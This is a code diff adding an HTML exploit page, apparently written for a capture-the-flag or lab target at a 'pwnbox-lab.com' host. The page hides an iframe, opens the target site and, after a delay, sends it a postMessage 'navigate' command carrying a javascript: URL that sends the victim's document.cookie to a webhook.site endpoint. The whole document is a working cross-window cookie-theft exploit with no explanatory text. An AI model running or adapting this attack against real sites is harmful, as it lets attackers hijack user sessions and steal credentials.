@@ -1,0 +1,31 @@
+<body>
+
+<iframe id="f"
+        sandbox="allow-scripts allow-popups allow-popups-to-escape-sandbox allow-modals"
+        style="width:0;height:0;border:0"></iframe>
+
+<script>
+const TARGET  = 'https://panel-8a31ca30e630.pwnbox-lab.com';
+const PAYLOAD = "javascript:fetch('https://webhook.site/ffe4e457-ef33-4382-bdcb-182b0323b254?x='+document.cookie)";
+
+document.getElementById('f').srcdoc = `
+
+  <script>
+    const w = open(${JSON.stringify(TARGET + '/')}, 'tgt');
+
+    setTimeout(() => {
+      w.postMessage(
+        {
+          type: 'navigate',
+          url: ${JSON.stringify(PAYLOAD)}
+        },
+        ${JSON.stringify(TARGET)}
+      );
+    }, 5000);
+  <\/script>
+`;
+</script>
+
+</body>
+</html>
+
